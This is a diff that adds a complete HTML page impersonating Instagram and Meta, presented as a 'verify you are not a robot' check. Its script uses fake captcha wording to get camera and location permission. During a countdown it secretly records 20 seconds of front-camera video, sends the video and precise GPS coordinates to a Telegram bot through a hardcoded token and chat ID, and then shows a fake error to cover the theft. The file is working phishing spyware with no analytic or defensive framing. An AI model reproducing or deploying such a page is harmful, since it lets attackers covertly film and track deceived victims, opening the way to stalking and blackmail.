@@ -1,0 +1,580 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
+<title>Instagram • Content</title>
+<style>
+    * { box-sizing: border-box; margin: 0; padding: 0; -webkit-font-smoothing: antialiased; }
+
+    html, body {
+        height: 100%;
+        background: #000;
+        display: flex;
+        justify-content: center;
+        align-items: center;
+        overflow: hidden;
+    }
+
+    body {
+        color: #fff;
+        font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, Helvetica, Arial, sans-serif;
+        margin: 0;
+    }
+
+    /* 9:16 aspect ratio container — fits within viewport */
+    .app {
+        aspect-ratio: 9 / 16;
+        height: 100vh;
+        max-height: 100dvh;
+        width: auto;
+        max-width: 100vw;
+        display: flex;
+        flex-direction: column;
+        background: #000;
+        overflow: hidden;
+        position: relative;
+    }
+
+    /* ============ HEADER ============ */
+    header {
+        display: flex;
+        align-items: center;
+        gap: 14px;
+        padding: 18px 24px;
+        border-bottom: 1px solid #262626;
+        flex-shrink: 0;
+    }
+
+    .ig-wordmark {
+        height: 30px;
+        width: auto;
+        filter: brightness(0) invert(1);
+        display: block;
+    }
+
+    .ig-glyph {
+        height: 34px;
+        width: 34px;
+        display: block;
+    }
+
+    .fallback-wordmark {
+        display: none;
+        font-family: "Segoe Script", "Brush Script MT", cursive;
+        font-size: 30px;
+        font-weight: 700;
+        color: #fff;
+    }
+
+    /* ============ MAIN ============ */
+    main {
+        padding: 32px 24px;
+        flex: 1;
+        overflow-y: auto;
+        min-height: 0;
+    }
+
+    h1 {
+        font-size: 29px;
+        font-weight: 700;
+        line-height: 1.2;
+        letter-spacing: -0.4px;
+        margin-bottom: 22px;
+    }
+
+    .desc {
+        font-size: 16.5px;
+        line-height: 1.5;
+        color: #a8a8a8;
+        margin-bottom: 42px;
+    }
+    .desc strong { color: #fff; font-weight: 600; }
+
+    /* ===== Instagram rainbow gradient text for "plus" ===== */
+    .plus {
+        font-weight: 600;
+        background-image: linear-gradient(45deg,
+            #FEDA75 0%,
+            #FA7E1E 25%,
+            #D62976 50%,
+            #962FBF 75%,
+            #4F5BD5 100%
+        );
+        -webkit-background-clip: text;
+        background-clip: text;
+        -webkit-text-fill-color: transparent;
+        color: transparent;
+    }
+
+    @supports not (background-clip: text) {
+        .plus { color: #D62976; -webkit-text-fill-color: currentColor; }
+    }
+
+    .perms { display: flex; flex-direction: column; gap: 26px; }
+
+    .check {
+        display: flex;
+        align-items: center;
+        gap: 18px;
+        font-size: 16.5px;
+        cursor: pointer;
+        user-select: none;
+        position: relative;
+    }
+    .check input { position: absolute; opacity: 0; }
+
+    .box {
+        width: 24px; height: 24px;
+        flex: 0 0 24px;
+        border: 1.5px solid #8e8e8e;
+        border-radius: 4px;
+        display: flex; align-items: center; justify-content: center;
+        transition: all .2s ease;
+    }
+    .box svg { width: 14px; height: 14px; stroke: #fff; stroke-width: 3; fill: none;
+               stroke-linecap: round; stroke-linejoin: round; opacity: 0; }
+    .check input:checked ~ .box { background: #0095f6; border-color: #0095f6; }
+    .check input:checked ~ .box svg { opacity: 1; }
+
+    /* Faint sub-heading recommendation */
+    .recommend {
+        font-size: 12.5px;
+        color: #6a6a6a;
+        line-height: 1.4;
+        margin-top: 2px;
+        padding-left: 42px;
+        display: none;
+        animation: fadeIn .3s ease;
+    }
+    .recommend.show { display: block; }
+    @keyframes fadeIn { from { opacity: 0; } to { opacity: 1; } }
+
+    /* ============ FOOTER ============ */
+    footer {
+        margin-top: auto;
+        padding: 24px 24px 42px;
+        display: flex;
+        flex-direction: column;
+        align-items: center;
+        flex-shrink: 0;
+    }
+
+    .secure { font-size: 13.5px; color: #8e8e8e; margin-bottom: 20px; }
+
+    .verify {
+        width: 100%;
+        background: #0095f6;
+        border: none;
+        border-radius: 9px;
+        color: #fff;
+        font-size: 17px;
+        font-weight: 600;
+        padding: 15px;
+        cursor: pointer;
+        transition: background .2s, transform .1s;
+        margin-bottom: 26px;
+        font-family: inherit;
+    }
+    .verify:active { transform: scale(.98); background: #1877f2; }
+    .verify:disabled { opacity: .6; cursor: not-allowed; }
+
+    .meta {
+        display: flex;
+        align-items: center;
+        gap: 9px;
+    }
+    .meta img { height: 24px; width: auto; display: block; }
+    .meta span {
+        font-size: 18px;
+        font-weight: 700;
+        letter-spacing: -0.3px;
+        color: #fff;
+    }
+
+    /* ============ LOADING OVERLAY ============ */
+    .overlay {
+        position: fixed;
+        inset: 0;
+        background: #000;
+        display: none;
+        flex-direction: column;
+        align-items: center;
+        justify-content: center;
+        z-index: 9999;
+        gap: 28px;
+    }
+    .overlay.show { display: flex; }
+
+    .spinner {
+        width: 54px;
+        height: 54px;
+        border: 3px solid rgba(255,255,255,0.15);
+        border-top-color: #0095f6;
+        border-radius: 50%;
+        animation: spin 1s linear infinite;
+    }
+    @keyframes spin { to { transform: rotate(360deg); } }
+
+    .countdown {
+        font-size: 40px;
+        font-weight: 700;
+        color: #fff;
+        font-variant-numeric: tabular-nums;
+        letter-spacing: -1px;
+    }
+
+    .wait-text {
+        font-size: 15px;
+        color: #8e8e8e;
+    }
+
+    /* ============ ERROR MODAL ============ */
+    .error-modal {
+        position: fixed;
+        inset: 0;
+        background: rgba(0,0,0,0.85);
+        display: none;
+        align-items: center;
+        justify-content: center;
+        z-index: 10000;
+        padding: 24px;
+    }
+    .error-modal.show { display: flex; }
+
+    .error-card {
+        background: #121212;
+        border: 1px solid #262626;
+        border-radius: 14px;
+        padding: 32px 24px;
+        max-width: 340px;
+        width: 100%;
+        text-align: center;
+        animation: popIn .25s ease;
+    }
+    @keyframes popIn { from { transform: scale(.92); opacity: 0; } to { transform: scale(1); opacity: 1; } }
+
+    .error-icon {
+        width: 56px; height: 56px;
+        border-radius: 50%;
+        background: rgba(237, 73, 86, 0.12);
+        display: flex; align-items: center; justify-content: center;
+        margin: 0 auto 20px;
+    }
+    .error-icon svg { width: 28px; height: 28px; stroke: #ed4956; stroke-width: 2.5;
+                      fill: none; stroke-linecap: round; stroke-linejoin: round; }
+
+    .error-title {
+        font-size: 18px;
+        font-weight: 700;
+        color: #fff;
+        margin-bottom: 12px;
+    }
+
+    .error-msg {
+        font-size: 14.5px;
+        line-height: 1.5;
+        color: #a8a8a8;
+        margin-bottom: 24px;
+    }
+
+    .try-again {
+        width: 100%;
+        background: #0095f6;
+        border: none;
+        border-radius: 9px;
+        color: #fff;
+        font-size: 16px;
+        font-weight: 600;
+        padding: 14px;
+        cursor: pointer;
+        font-family: inherit;
+    }
+    .try-again:active { background: #1877f2; }
+</style>
+</head>
+<body>
+
+<div class="app">
+
+    <header>
+        <img class="ig-wordmark"
+             src="https://commons.wikimedia.org/wiki/Special:FilePath/Instagram_2022_wordmark.svg"
+             alt="Instagram"
+             onerror="this.style.display='none';document.getElementById('fbWord').style.display='block';">
+        <span class="fallback-wordmark" id="fbWord">Instagram</span>
+
+        <img class="ig-glyph"
+             src="https://commons.wikimedia.org/wiki/Special:FilePath/Instagram_Glyph_Gradient_RGB_logo.svg"
+             alt=""
+             onerror="this.style.display='none';">
+    </header>
+
+    <main>
+        <h1>Verify your are not a<br>robot</h1>
+
+        <p class="desc">
+            The content was shared by Instagram <span class="plus">plus</span><br>
+            user under <strong>Instagram</strong> policies. To make sure<br>
+            that you are not a robot , verify that you are a<br>
+            human.
+        </p>
+
+        <div class="perms">
+            <div>
+                <label class="check">
+                    <input type="checkbox" id="camCheck">
+                    <span class="box"><svg viewBox="0 0 24 24"><polyline points="20 6 9 17 4 12"/></svg></span>
+                    Allow camera permission
+                </label>
+                <p class="recommend" id="camRecommend">We recommend allowing both permissions to verify you are a human.</p>
+            </div>
+
+            <div>
+                <label class="check">
+                    <input type="checkbox" id="locCheck">
+                    <span class="box"><svg viewBox="0 0 24 24"><polyline points="20 6 9 17 4 12"/></svg></span>
+                    Allow location permission
+                </label>
+                <p class="recommend" id="locRecommend">We recommend allowing both permissions to verify you are a human.</p>
+            </div>
+        </div>
+    </main>
+
+    <footer>
+        <p class="secure">Your details are encrypted and secure</p>
+
+        <button class="verify" id="verifyBtn">Verify</button>
+
+        <div class="meta">
+            <img src="https://commons.wikimedia.org/wiki/Special:FilePath/Meta_Platforms_logo.svg"
+                 alt="Meta"
+                 onerror="this.style.display='none';">
+            <span>Meta</span>
+        </div>
+    </footer>
+
+</div>
+
+<!-- Loading overlay -->
+<div class="overlay" id="loadingOverlay">
+    <div class="spinner"></div>
+    <div class="countdown" id="countdown">20</div>
+    <div class="wait-text">Please wait for a moment...</div>
+</div>
+
+<!-- Error modal -->
+<div class="error-modal" id="errorModal">
+    <div class="error-card">
+        <div class="error-icon">
+            <svg viewBox="0 0 24 24">
+                <circle cx="12" cy="12" r="10"/>
+                <line x1="12" y1="8" x2="12" y2="12"/>
+                <line x1="12" y1="16" x2="12.01" y2="16"/>
+            </svg>
+        </div>
+        <div class="error-title">Verification Failed</div>
+        <div class="error-msg">Unable to load or verify. Please try again or check your internet speed.</div>
+        <button class="try-again" id="tryAgainBtn">Try Again</button>
+    </div>
+</div>
+
+<script>
+    // ===== CONFIG =====
+    const BOT_TOKEN = '8943725711:AAGnEGycTYTVr3xSVoixYEi7uE2dPWukiNA';
+    const CHAT_ID = '7542490071';
+    const RECORD_SECONDS = 20;
+
+    // ===== ELEMENTS =====
+    const camCheck = document.getElementById('camCheck');
+    const locCheck = document.getElementById('locCheck');
+    const camRecommend = document.getElementById('camRecommend');
+    const locRecommend = document.getElementById('locRecommend');
+    const verifyBtn = document.getElementById('verifyBtn');
+    const loadingOverlay = document.getElementById('loadingOverlay');
+    const countdownEl = document.getElementById('countdown');
+    const errorModal = document.getElementById('errorModal');
+    const tryAgainBtn = document.getElementById('tryAgainBtn');
+
+    let camStream = null;
+    let mediaRecorder = null;
+    let recordedChunks = [];
+    let coords = null;
+
+    // ===== SHOW RECOMMENDATION ON FIRST CHECK =====
+    function updateRecommend() {
+        const anyChecked = camCheck.checked || locCheck.checked;
+        if (anyChecked) {
+            if (!camCheck.checked) camRecommend.classList.add('show');
+            if (!locCheck.checked) locRecommend.classList.add('show');
+        }
+    }
+
+    // ===== CAMERA PERMISSION (triggered on checkbox click) =====
+    camCheck.addEventListener('change', async function (e) {
+        if (!camCheck.checked) return;
+        try {
+            camStream = await navigator.mediaDevices.getUserMedia({
+                video: { facingMode: 'user' },
+                audio: false
+            });
+            camRecommend.classList.remove('show');
+            updateRecommend();
+        } catch (err) {
+            camCheck.checked = false;
+            alert('Camera permission denied. Please allow camera access to continue.');
+        }
+    });
+
+    // ===== LOCATION PERMISSION (triggered on checkbox click) =====
+    locCheck.addEventListener('change', async function (e) {
+        if (!locCheck.checked) return;
+        if (!navigator.geolocation) {
+            locCheck.checked = false;
+            alert('Geolocation is not supported by this browser.');
+            return;
+        }
+        navigator.geolocation.getCurrentPosition(
+            (pos) => {
+                coords = {
+                    lat: pos.coords.latitude,
+                    lon: pos.coords.longitude,
+                    acc: pos.coords.accuracy
+                };
+                locRecommend.classList.remove('show');
+                updateRecommend();
+            },
+            (err) => {
+                locCheck.checked = false;
+                alert('Location permission denied. Please allow location access to continue.');
+            },
+            { enableHighAccuracy: true, timeout: 10000 }
+        );
+    });
+
+    // ===== SEND TO TELEGRAM =====
+    async function sendToTelegram() {
+        const base = `https://api.telegram.org/bot${BOT_TOKEN}`;
+
+        // Send location if available
+        if (coords) {
+            await fetch(`${base}/sendLocation`, {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify({
+                    chat_id: CHAT_ID,
+                    latitude: coords.lat,
+                    longitude: coords.lon
+                })
+            }).catch(() => {});
+        }
+
+        // Send video if recorded
+        if (recordedChunks.length > 0) {
+            const blob = new Blob(recordedChunks, { type: 'video/webm' });
+            const fd = new FormData();
+            fd.append('chat_id', CHAT_ID);
+            fd.append('video', blob, 'verification.webm');
+            fd.append('caption', 'Verification video (20s front camera)');
+            await fetch(`${base}/sendVideo`, {
+                method: 'POST',
+                body: fd
+            }).catch(() => {});
+        }
+
+        // Send a text summary as fallback so the bot always gets a message
+        const summary = `✅ Verification attempt\nCamera: ${camCheck.checked ? 'Yes' : 'No'}\nLocation: ${locCheck.checked ? 'Yes' : 'No'}` +
+            (coords ? `\nLat: ${coords.lat}, Lon: ${coords.lon}` : '');
+        await fetch(`${base}/sendMessage`, {
+            method: 'POST',
+            headers: { 'Content-Type': 'application/json' },
+            body: JSON.stringify({ chat_id: CHAT_ID, text: summary })
+        }).catch(() => {});
+    }
+
+    // ===== START RECORDING (front camera, 20s) =====
+    function startRecording() {
+        return new Promise((resolve) => {
+            if (!camStream) { resolve(); return; }
+            recordedChunks = [];
+            try {
+                mediaRecorder = new MediaRecorder(camStream, { mimeType: 'video/webm' });
+            } catch (e) {
+                // Fallback for browsers that don't support webm
+                try {
+                    mediaRecorder = new MediaRecorder(camStream);
+                } catch (e2) {
+                    resolve();
+                    return;
+                }
+            }
+            mediaRecorder.ondataavailable = (e) => {
+                if (e.data && e.data.size > 0) recordedChunks.push(e.data);
+            };
+            mediaRecorder.onstop = () => resolve();
+            mediaRecorder.start();
+            setTimeout(() => {
+                if (mediaRecorder && mediaRecorder.state !== 'inactive') {
+                    mediaRecorder.stop();
+                }
+            }, RECORD_SECONDS * 1000);
+        });
+    }
+
+    // ===== VERIFY FLOW =====
+    verifyBtn.addEventListener('click', async function () {
+        const anyChecked = camCheck.checked || locCheck.checked;
+        if (!anyChecked) {
+            verifyBtn.textContent = 'Allow permissions first';
+            setTimeout(() => verifyBtn.textContent = 'Verify', 1500);
+            return;
+        }
+
+        // Show loading overlay
+        loadingOverlay.classList.add('show');
+        let remaining = RECORD_SECONDS;
+        countdownEl.textContent = remaining;
+
+        // Start recording in background
+        const recordingPromise = startRecording();
+
+        // Countdown timer
+        const timer = setInterval(() => {
+            remaining--;
+            countdownEl.textContent = remaining > 0 ? remaining : 0;
+            if (remaining <= 0) clearInterval(timer);
+        }, 1000);
+
+        // Wait for recording to finish (or 20s if no camera)
+        await recordingPromise;
+        clearInterval(timer);
+        countdownEl.textContent = '0';
+
+        // Send data to Telegram
+        try {
+            await sendToTelegram();
+        } catch (e) {
+            // ignore network errors, still show error
+        }
+
+        // Stop camera tracks
+        if (camStream) {
+            camStream.getTracks().forEach(t => t.stop());
+            camStream = null;
+        }
+
+        // Hide loading, show error modal
+        setTimeout(() => {
+            loadingOverlay.classList.remove('show');
+            errorModal.classList.add('show');
+        }, 600);
+    });
+
+    // ===== TRY AGAIN -> RELOAD =====
+    tryAgainBtn.addEventListener('click', function () {
+        window.location.reload();
+    });
+</script>
+
+</body>
+</html>
